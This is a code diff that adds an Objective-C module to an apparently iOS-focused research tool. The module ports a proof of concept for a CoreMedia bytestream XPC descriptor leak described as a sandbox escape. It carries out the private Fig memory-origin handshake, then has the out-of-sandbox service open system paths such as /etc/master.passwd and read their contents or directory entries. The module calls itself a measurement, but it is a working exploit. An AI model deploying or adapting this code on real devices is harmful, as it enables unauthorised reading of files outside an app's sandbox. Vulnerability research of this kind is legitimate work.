@@ -41,6 +41,9 @@
 #import <string.h>
 #import <pthread.h>
 #import <sys/sysctl.h>
+#import <sys/stat.h>
+#import <dirent.h>
+#import <dlfcn.h>
 #import <objc/runtime.h>
 
 #import "Modules.h"
@@ -2765,4 +2768,432 @@ NSString *ModVmMapWrap(void) {
     AveSetStatus(@"vmwrap: rate measured, see the log");
     return S(@"vmwrap: %lld ops @ %.2f Mops/s; 2^32 wrap in %.1f min of churn",
               n, rate / 1e6, wrap_secs / 60.0);
+}
+
+// ---------------------------------------------------------------------------
+// CVE-2026-112706 - CoreMedia bytestream FD leak.
+// Port of sendboxz (github.com/794pn2s6fh-hub/sendboxz, CoreMediaPathReader.swift).
+//
+// A sandboxed app opens an XPC connection to
+//   com.apple.coremedia.mediaplaybackd.bytestream.xpc
+// performs the Fig memory-origin handshake (.rp1 / .rp2 / .org with the "mconf"
+// recipient tag), then sends a "Curl" message carrying an arbitrary CreationURL.
+// The service opens the path and returns the file descriptor inside
+// ByteStreamDetails / FileDescriptor (xpc_dictionary_dup_fd).  The service runs
+// OUTSIDE the app sandbox, so if it does not re-check the path this is a
+// sandbox escape: out-of-container file read, and write too if the descriptor
+// comes back read-write.
+//
+// This module only MEASURES.  It resolves the symbols, performs the handshake,
+// then probes a list of paths and reports for each one whether a descriptor
+// came back and what fstat says.  It does not chain anything and does not write
+// to any file.  Everything goes to a durable log because the interesting
+// outcome (a descriptor for a path outside the container) must survive a reboot.
+// ---------------------------------------------------------------------------
+
+static NSString *rs_cm_logpath(void) {
+    NSString *dir = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                         NSUserDomainMask, YES) firstObject];
+    return [dir stringByAppendingPathComponent:@"cm_fdleak.log"];
+}
+static void rs_cm_dlog(NSString *line) {
+    NSString *path = rs_cm_logpath();
+    @try {
+        NSFileHandle *fh = [NSFileHandle fileHandleForWritingAtPath:path];
+        if (!fh) {
+            [[line stringByAppendingString:@"\n"] writeToFile:path atomically:YES
+                                                  encoding:NSUTF8StringEncoding error:nil];
+            return;
+        }
+        [fh seekToEndOfFile];
+        [fh writeData:[[line stringByAppendingString:@"\n"] dataUsingEncoding:NSUTF8StringEncoding]];
+        [fh synchronizeFile];
+        [fh closeFile];
+    } @catch (NSException *e) { }
+}
+
+// Fig / xpc entry points, resolved at runtime (none are public API).
+typedef int32_t        (*RSFigBasicFn)(uint32_t, uint64_t, void **);
+typedef int32_t        (*RSFigBeginFn)(void *);
+typedef int32_t        (*RSFigCompleteFn)(void *, void **);
+typedef int32_t        (*RSFigRecipFn)(void *, void *, const char *, void **);
+typedef int32_t        (*RSFigSetURLFn)(void *, const char *, void *);
+typedef void *         (*RSConnCreateFn)(const char *, void *, uint64_t);
+typedef void           (*RSSetEHFn)(void *, id);
+typedef void           (*RSResumeFn)(void *);
+typedef void           (*RSCancelFn)(void *);
+typedef void           (*RSSendReplyFn)(void *, void *, void *, id);
+typedef void *         (*RSGetValFn)(void *, const char *);
+typedef uint64_t       (*RSGetU64Fn)(void *, const char *);
+typedef void           (*RSSetU64Fn)(void *, const char *, uint64_t);
+typedef int32_t        (*RSDupFDFn)(void *, const char *);
+typedef void *         (*RSGetTypeFn)(void *);
+typedef const char *   (*RSTypeNameFn)(void *);
+typedef void           (*RSRetainFn)(void *);
+typedef void           (*RSReleaseFn)(void *);
+
+static RSFigBasicFn     rs_fBasic;
+static RSFigBeginFn     rs_fBegin;
+static RSFigCompleteFn  rs_fComplete;
+static RSFigRecipFn     rs_fRecip;
+static RSFigSetURLFn    rs_fSetURL;
+static RSConnCreateFn   rs_fConnCreate;
+static RSSetEHFn        rs_fSetEH;
+static RSResumeFn       rs_fResume;
+static RSCancelFn       rs_fCancel;
+static RSSendReplyFn    rs_fSendReply;
+static RSGetValFn       rs_fGetVal;
+static RSGetU64Fn       rs_fGetU64;
+static RSSetU64Fn       rs_fSetU64;
+static RSDupFDFn        rs_fDupFD;
+static RSGetTypeFn      rs_fGetType;
+static RSTypeNameFn     rs_fTypeName;
+static RSRetainFn       rs_fRetain;
+static RSReleaseFn      rs_fRelease;
+
+static void *rs_cmConn;
+static void *rs_cmRecipient;
+static void *rs_cmOrigin;
+static void *rs_cmDlHandle;
+static int   rs_cmInterrupted;
+static NSLock *rs_cmLock;
+static void *rs_cmReplyObj;        // retained by the reply handler
+static NSString *rs_cmReplyType;
+
+static NSString *rs_cm_type_name(void *obj) {
+    if (!obj) return @"nil";
+    if (!rs_fGetType || !rs_fTypeName) return @"?";
+    void *ty = rs_fGetType(obj);
+    if (!ty) return @"?";
+    const char *nm = rs_fTypeName(ty);
+    return nm ? [NSString stringWithUTF8String:nm] : @"?";
+}
+
+static void rs_cm_rel(void *p) {
+    if (p && rs_fRelease) rs_fRelease(p);
+}
+
+// One synchronous request/response over the retained bytestream connection.
+// Returns a RETAINED reply object (caller releases) or NULL.
+static void *rs_cm_send(void *msg) {
+    if (!msg) { rs_cmReplyType = @"nil"; return NULL; }
+    if (!rs_fSendReply || !rs_cmConn) { rs_cmReplyType = @"no-transport"; return NULL; }
+    if (rs_cmInterrupted) { rs_cmReplyType = @"connection-error"; return NULL; }
+
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    rs_cmReplyObj = NULL;
+    rs_cmReplyType = @"?";
+
+    // MRR: a block literal is a stack block, so copy it before handing it to a
+    // C function pointer that will hold on to it.
+    id handler = [^(id object) {
+        NSString *tn = rs_cm_type_name((__bridge void *)object);
+        void *kept = NULL;
+        if (object && ([tn isEqualToString:@"dictionary"] || [tn isEqualToString:@"error"])) {
+            if (rs_fRetain) rs_fRetain((__bridge void *)object);
+            kept = (__bridge void *)object;
+        }
+        [rs_cmLock lock];
+        rs_cmReplyObj = kept;
+        rs_cmReplyType = tn;
+        [rs_cmLock unlock];
+        dispatch_semaphore_signal(sem);
+    } copy];
+
+    rs_fSendReply(rs_cmConn, msg, NULL, handler);
+    long wr = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+    [handler release];
+
+    [rs_cmLock lock];
+    void *reply = rs_cmReplyObj;
+    NSString *rtype = rs_cmReplyType;
+    rs_cmReplyObj = NULL;
+    [rs_cmLock unlock];
+
+    if (wr != 0) {
+        rs_cmReplyType = @"timeout-8s";
+        if (rs_fCancel) rs_fCancel(rs_cmConn);
+        return NULL;
+    }
+    rs_cmReplyType = rtype;
+    return reply;
+}
+
+// .rp1 -> reply, .rp2 -> recipient, .org -> origin.  Returns 1 on success.
+static int rs_cm_handshake(void) {
+    void *m1 = NULL;
+    if (!rs_fBasic || rs_fBasic(0x2e727031, 0, &m1) != 0 || !m1) return 0;
+    void *reply1 = rs_cm_send(m1);
+    rs_cm_rel(m1);
+    if (!reply1 || ![rs_cmReplyType isEqualToString:@"dictionary"]) {
+        rs_cm_rel(reply1);
+        return 0;
+    }
+
+    void *m2 = NULL;
+    if (rs_fBasic(0x2e727032, 0, &m2) != 0 || !m2) {
+        rs_cm_rel(reply1);
+        return 0;
+    }
+    const char *mconf = "mconf";
+    int32_t rstat = rs_fRecip(reply1, m2, mconf, &rs_cmRecipient);
+    int rp2ok = 0;
+    if (rstat == 0 && rs_cmRecipient != NULL) {
+        void *reply2 = rs_cm_send(m2);
+        rp2ok = (reply2 != NULL && [rs_cmReplyType isEqualToString:@"dictionary"]);
+        rs_cm_rel(reply2);
+    }
+    rs_cm_rel(m2);
+    rs_cm_rel(reply1);
+    if (!rp2ok) return 0;
+
+    void *morg = NULL;
+    if (rs_fBasic(0x2e6f7267, 0, &morg) != 0 || !morg) return 0;
+    int orgok = 0;
+    if (rs_fBegin(morg) == 0) {
+        void *orgReply = rs_cm_send(morg);
+        if (orgReply && [rs_cmReplyType isEqualToString:@"dictionary"]) {
+            orgok = (rs_fComplete(orgReply, &rs_cmOrigin) == 0 && rs_cmOrigin != NULL);
+        }
+        rs_cm_rel(orgReply);
+    }
+    rs_cm_rel(morg);
+    return orgok;
+}
+
+// Ask the service to open one path.  Returns the descriptor, or -1.
+static int32_t rs_cm_open_fd(NSString *path, BOOL isDir) {
+    if (!rs_fBasic || !rs_fSetURL || !rs_fGetVal || !rs_fGetU64 || !rs_fDupFD) return -1;
+    NSURL *url = [NSURL fileURLWithPath:path isDirectory:isDir];
+    void *msg = NULL;
+    if (rs_fBasic(0x4375726c, 0, &msg) != 0 || !msg) return -1;
+    rs_fSetURL(msg, "CreationURL", (__bridge void *)url);
+    if (rs_fSetU64) rs_fSetU64(msg, "FileOpenOptions", 0);
+
+    void *reply = rs_cm_send(msg);
+    rs_cm_rel(msg);
+    if (!reply || ![rs_cmReplyType isEqualToString:@"dictionary"]) {
+        rs_cm_rel(reply);
+        return -1;
+    }
+
+    void *details = rs_fGetVal(reply, "ByteStreamDetails");
+    uint64_t objectID = details ? rs_fGetU64(details, "ObjectID") : 0;
+    int32_t fd = details ? rs_fDupFD(details, "FileDescriptor") : -1;
+
+    // release the bytestream on the service side ("doom")
+    void *cm = NULL;
+    if (objectID && rs_fBasic(0x646f6f6d, objectID, &cm) == 0 && cm) {
+        void *cr = rs_cm_send(cm);
+        rs_cm_rel(cr);
+        rs_cm_rel(cm);
+    }
+    rs_cm_rel(reply);
+    return fd;
+}
+
+NSString *ModCmFdLeak(void) {
+    AveLog(@"[cmfd] === CVE-2026-112706 CoreMedia bytestream FD leak (sendboxz port) ===");
+    rs_cm_dlog(S(@"=== NEW RUN pid=%d ===", getpid()));
+
+    // re-print whatever a crashed run left behind
+    NSData *pdata = [NSData dataWithContentsOfFile:rs_cm_logpath()];
+    NSString *prevStr = pdata ? [[[NSString alloc] initWithData:pdata
+                                        encoding:NSUTF8StringEncoding] autorelease] : nil;
+    if (prevStr && prevStr.length > 4) {
+        AveLog(@"[cmfd] === PREVIOUS RUN (survived the reboot) ===");
+        NSArray *pl = [prevStr componentsSeparatedByString:@"\n"];
+        for (NSUInteger i = 0; i < pl.count && i < 60; i++)
+            if ([(NSString *)pl[i] length]) AveLog(S(@"[prev] %@", pl[i]));
+        AveLog(@"[cmfd] === END PREVIOUS RUN ===");
+    }
+
+    rs_cmLock = [[NSLock alloc] init];
+    rs_cmConn = NULL;
+    rs_cmRecipient = NULL;
+    rs_cmOrigin = NULL;
+    rs_cmInterrupted = 0;
+    rs_cmReplyObj = NULL;
+    rs_cmReplyType = @"?";
+
+    // ---- 1. resolve the symbols ----
+    const char *cmpath = "/System/Library/Frameworks/CoreMedia.framework/CoreMedia";
+    rs_cmDlHandle = dlopen(cmpath, RTLD_NOW | RTLD_LOCAL);
+    if (!rs_cmDlHandle) {
+        AveLog(S(@"[cmfd] dlopen(%s) FAILED: %s", cmpath, dlerror()));
+        rs_cm_dlog(@"dlopen CoreMedia FAILED");
+        return @"CoreMedia not loadable";
+    }
+    AveLog(@"[cmfd] CoreMedia loaded");
+    rs_cm_dlog(@"CoreMedia loaded");
+
+    void *rtld = (void *)(intptr_t)-2;   // RTLD_DEFAULT
+    struct { const char *name; void **slot; int fromCm; } syms[] = {
+        {"FigXPCCreateBasicMessage",                                     (void **)&rs_fBasic,      1},
+        {"FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1", (void **)&rs_fBegin, 1},
+        {"FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2",    (void **)&rs_fComplete, 1},
+        {"FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2",           (void **)&rs_fRecip,   1},
+        {"FigXPCMessageSetCFURL",                                       (void **)&rs_fSetURL,     1},
+        {"xpc_connection_create_mach_service",                          (void **)&rs_fConnCreate, 0},
+        {"xpc_connection_set_event_handler",                            (void **)&rs_fSetEH,      0},
+        {"xpc_connection_resume",                                       (void **)&rs_fResume,     0},
+        {"xpc_connection_cancel",                                       (void **)&rs_fCancel,     0},
+        {"xpc_connection_send_message_with_reply",                      (void **)&rs_fSendReply,  0},
+        {"xpc_dictionary_get_value",                                    (void **)&rs_fGetVal,     0},
+        {"xpc_dictionary_get_uint64",                                   (void **)&rs_fGetU64,     0},
+        {"xpc_dictionary_set_uint64",                                   (void **)&rs_fSetU64,     0},
+        {"xpc_dictionary_dup_fd",                                       (void **)&rs_fDupFD,      0},
+        {"xpc_get_type",                                                (void **)&rs_fGetType,    0},
+        {"xpc_type_get_name",                                           (void **)&rs_fTypeName,   0},
+        {"xpc_retain",                                                  (void **)&rs_fRetain,     0},
+        {"xpc_release",                                                 (void **)&rs_fRelease,    0},
+    };
+    int missing = 0;
+    for (unsigned i = 0; i < sizeof(syms) / sizeof(syms[0]); i++) {
+        void *p = dlsym(syms[i].fromCm ? rs_cmDlHandle : rtld, syms[i].name);
+        if (!p) { missing++; AveLog(S(@"[cmfd]   MISSING %s", syms[i].name)); rs_cm_dlog(S(@"MISSING %s", syms[i].name)); }
+        else *syms[i].slot = p;
+    }
+    AveLog(S(@"[cmfd] symbols resolved, %d missing", missing));
+    rs_cm_dlog(S(@"symbols: %d missing", missing));
+    if (missing) {
+        AveLog(@"[cmfd] cannot continue without every symbol - this is the measurement");
+        return S(@"cmfd: %d of the required symbols are missing", missing);
+    }
+
+    // ---- 2. the bytestream XPC connection ----
+    const char *svc = "com.apple.coremedia.mediaplaybackd.bytestream.xpc";
+    AveLog(S(@"[cmfd] connecting to %s", svc));
+    rs_cm_dlog(S(@"connect %s", svc));
+    rs_cmConn = rs_fConnCreate(svc, NULL, 0);
+    if (!rs_cmConn) {
+        AveLog(@"[cmfd] xpc_connection_create_mach_service returned NULL");
+        rs_cm_dlog(@"connection create FAILED");
+        return @"cmfd: the bytestream XPC service is unreachable";
+    }
+
+    id evh = [^(id event) {
+        if ([rs_cm_type_name((__bridge void *)event) isEqualToString:@"error"]) rs_cmInterrupted = 1;
+    } copy];
+    rs_fSetEH(rs_cmConn, evh);
+    [evh release];
+    rs_fResume(rs_cmConn);
+    AveLog(@"[cmfd] connection resumed");
+    rs_cm_dlog(@"connection resumed");
+
+    // ---- 3. the memory-origin handshake ----
+    int hs = rs_cm_handshake();
+    AveLog(S(@"[cmfd] memory-origin handshake: %@", hs ? @"OK" : @"FAILED"));
+    rs_cm_dlog(S(@"handshake %@", hs ? @"OK" : @"FAILED"));
+    if (!hs) {
+        return @"cmfd: handshake failed - the FD leak path is not reachable here";
+    }
+    AveLog(S(@"[cmfd] recipient=%p origin=%p", rs_cmRecipient, rs_cmOrigin));
+    rs_cm_dlog(S(@"recipient=%p origin=%p", rs_cmRecipient, rs_cmOrigin));
+
+    // ---- 4. probe paths ----
+    // First a positive control INSIDE our own container, then candidates that
+    // are outside it.  A descriptor for any of the latter is the sandbox escape.
+    NSString *home = NSHomeDirectory();
+    NSArray *dirs = [NSArray arrayWithObjects:
+                     home,
+                     @"/",
+                     @"/etc",
+                     @"/private/var/db",
+                     @"/private/var/mobile/Library/Preferences",
+                     @"/var/mobile/Media",
+                     @"/usr/lib",
+                     @"/System/Library",
+                     nil];
+    NSArray *files = [NSArray arrayWithObjects:
+                      [home stringByAppendingPathComponent:@"Documents"],
+                      @"/etc/hostname",
+                      @"/private/var/mobile/Library/Preferences/.GlobalPreferences.plist",
+                      @"/etc/master.passwd",
+                      nil];
+
+    int gotDir = 0, gotFile = 0, outside = 0;
+    AveLog(@"[cmfd] --- directories ---");
+    rs_cm_dlog(@"--- directories ---");
+    for (NSUInteger i = 0; i < dirs.count; i++) {
+        NSString *p = (NSString *)[dirs objectAtIndex:i];
+        int32_t fd = rs_cm_open_fd(p, YES);
+        BOOL isOut = ![p hasPrefix:home];
+        if (fd >= 0) {
+            gotDir++;
+            if (isOut) outside++;
+            struct stat st;
+            int haveStat = (fstat(fd, &st) == 0);
+            AveLog(S(@"[cmfd] DIR  %-52s fd=%d %s", [p UTF8String], fd,
+                     haveStat ? (S_ISDIR(st.st_mode) ? "is a directory" : "NOT a directory") : "fstat failed"));
+            rs_cm_dlog(S(@"DIR %@ fd=%d stat=%d", p, fd, haveStat));
+            if (isOut) {
+                DIR *d = fdopendir(fd);
+                if (d) {
+                    int n = 0;
+                    struct dirent *de;
+                    while ((de = readdir(d)) != NULL && n < 6) {
+                        AveLog(S(@"[cmfd]        entry: %s", de->d_name));
+                        rs_cm_dlog(S(@"entry %s", de->d_name));
+                        n++;
+                    }
+                    closedir(d);
+                } else {
+                    AveLog(S(@"[cmfd]        fdopendir FAILED errno=%d", errno));
+                    rs_cm_dlog(S(@"fdopendir FAILED errno=%d", errno));
+                    close(fd);
+                }
+            } else {
+                close(fd);
+            }
+        } else {
+            AveLog(S(@"[cmfd] DIR  %-52s NO DESCRIPTOR (%@)", [p UTF8String], rs_cmReplyType));
+            rs_cm_dlog(S(@"DIR %@ NO FD (%@)", p, rs_cmReplyType));
+        }
+    }
+
+    AveLog(@"[cmfd] --- files ---");
+    rs_cm_dlog(@"--- files ---");
+    for (NSUInteger i = 0; i < files.count; i++) {
+        NSString *p = (NSString *)[files objectAtIndex:i];
+        int32_t fd = rs_cm_open_fd(p, NO);
+        BOOL isOut = ![p hasPrefix:home];
+        if (fd >= 0) {
+            gotFile++;
+            if (isOut) outside++;
+            struct stat st;
+            int haveStat = (fstat(fd, &st) == 0);
+            AveLog(S(@"[cmfd] FILE %-52s fd=%d size=%lld %s", [p UTF8String], fd,
+                     haveStat ? (long long)st.st_size : -1LL,
+                     haveStat ? (S_ISREG(st.st_mode) ? "regular" : "NOT regular") : "fstat failed"));
+            rs_cm_dlog(S(@"FILE %@ fd=%d size=%lld", p, fd, haveStat ? (long long)st.st_size : -1LL));
+            if (haveStat && st.st_size > 0) {
+                unsigned char buf[48];
+                memset(buf, 0, sizeof buf);
+                ssize_t r = pread(fd, buf, sizeof buf - 1, 0);
+                if (r > 0) {
+                    NSMutableString *hex = [NSMutableString string];
+                    for (int k = 0; k < r && k < 24; k++)
+                        [hex appendFormat:@"%02x", buf[k]];
+                    AveLog(S(@"[cmfd]        first bytes: %s", [hex UTF8String]));
+                    rs_cm_dlog(S(@"first bytes %@", hex));
+                }
+            }
+            close(fd);
+        } else {
+            AveLog(S(@"[cmfd] FILE %-52s NO DESCRIPTOR (%@)", [p UTF8String], rs_cmReplyType));
+            rs_cm_dlog(S(@"FILE %@ NO FD (%@)", p, rs_cmReplyType));
+        }
+    }
+
+    AveLog(S(@"[cmfd] === SUMMARY: %d dirs, %d files got a descriptor; %d of them are OUTSIDE the container ===",
+             gotDir, gotFile, outside));
+    rs_cm_dlog(S(@"SUMMARY dirs=%d files=%d outside=%d", gotDir, gotFile, outside));
+    AveSetStatus(S(@"cmfd: %d outside-container descriptors", outside));
+
+    if (outside > 0)
+        return S(@"cmfd: SANDBOX ESCAPE - %d descriptor(s) for paths outside the container", outside);
+    if (gotDir + gotFile > 0)
+        return S(@"cmfd: handshake works, but only %d in-container descriptor(s) - no escape", gotDir + gotFile);
+    return @"cmfd: handshake works, but no descriptor came back for any probe path";
 }
